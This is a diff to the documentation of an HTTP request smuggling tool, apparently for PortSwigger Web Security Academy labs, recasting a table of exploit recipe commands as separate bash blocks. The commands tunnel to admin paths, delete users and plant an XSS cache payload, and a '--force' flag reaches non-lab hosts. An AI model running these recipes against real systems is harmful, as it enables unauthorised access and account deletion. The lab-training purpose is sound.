@@ -209,17 +209,59 @@ No path is hardcoded to `/admin`.
 
 ### Recipe commands
 
-| Flag or recipe | One line | Command |
-| --- | --- | --- |
-| `--exploit list` | List all recipes. | `smuggler --exploit list` |
-| `h2-auth` | Lab 19. Leaks the key, then tunnels the admin path and delete path. | `smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator` |
-| `h2-auth` + `-I` | Skip the leak with a known key. | `smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator -I 'X-FRONTEND-KEY: 1234'` |
-| `h2-auth` + leak flags | Set the delete path, short path, leak path, leak param, and leak length. | `smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator --delete-path '/administrator/delete?username=carlos' --short-path /login --leak-path / --leak-param search --leak-length 180` |
-| `h2-cache` | Lab 20. Tunnels the XSS path and checks the cache. | `smuggler -u https://LAB.web-security-academy.net/ --exploit h2-cache --cache-path /home --cache-target '/static?' --xss '<script>alert(1)</script>' --pad 16 --cachebuster 42` |
-| `admin-clte` | Lab 6. CL.TE admin and delete tunnel. | `smuggler -u https://LAB.web-security-academy.net/ --exploit admin-clte --admin-path /manage --internal-host admin.internal --delete-path '/internal/remove?user=carlos'` |
-| `admin-tecl` | Lab 7. TE.CL admin and delete tunnel. | `smuggler -u https://LAB.web-security-academy.net/ --exploit admin-tecl --admin-path /manage --delete-user bob` |
-| `--confirm` | Send the recipe. Without it you get a dry run. | `smuggler -u https://LAB.web-security-academy.net/ --exploit admin-clte --confirm` |
-| `--force` | Allow hosts outside localhost and academy labs. | `smuggler -u https://example.com/ --exploit admin-clte --force` |
+To list all recipes:
+
+```bash
+smuggler --exploit list
+```
+
+To exploit lab 19 with a custom admin path:
+
+```bash
+smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator
+```
+
+To skip the leak with a known key:
+
+```bash
+smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator -I 'X-FRONTEND-KEY: 1234'
+```
+
+To set the delete path, short path, leak path, leak param, and leak length:
+
+```bash
+smuggler -u https://LAB.web-security-academy.net/ --exploit h2-auth --admin-path /administrator --delete-path '/administrator/delete?username=carlos' --short-path /login --leak-path / --leak-param search --leak-length 180
+```
+
+To exploit lab 20 and check the cache:
+
+```bash
+smuggler -u https://LAB.web-security-academy.net/ --exploit h2-cache --cache-path /home --cache-target '/static?' --xss '<script>alert(1)</script>' --pad 16 --cachebuster 42
+```
+
+To exploit lab 6 with CL.TE:
+
+```bash
+smuggler -u https://LAB.web-security-academy.net/ --exploit admin-clte --admin-path /manage --internal-host admin.internal --delete-path '/internal/remove?user=carlos'
+```
+
+To exploit lab 7 with TE.CL:
+
+```bash
+smuggler -u https://LAB.web-security-academy.net/ --exploit admin-tecl --admin-path /manage --delete-user bob
+```
+
+To send the recipe instead of a dry run:
+
+```bash
+smuggler -u https://LAB.web-security-academy.net/ --exploit admin-clte --confirm
+```
+
+To allow a host outside localhost and academy labs:
+
+```bash
+smuggler -u https://example.com/ --exploit admin-clte --force
+```
 
 Use `--force` only on hosts you own or have written permission to test.
 
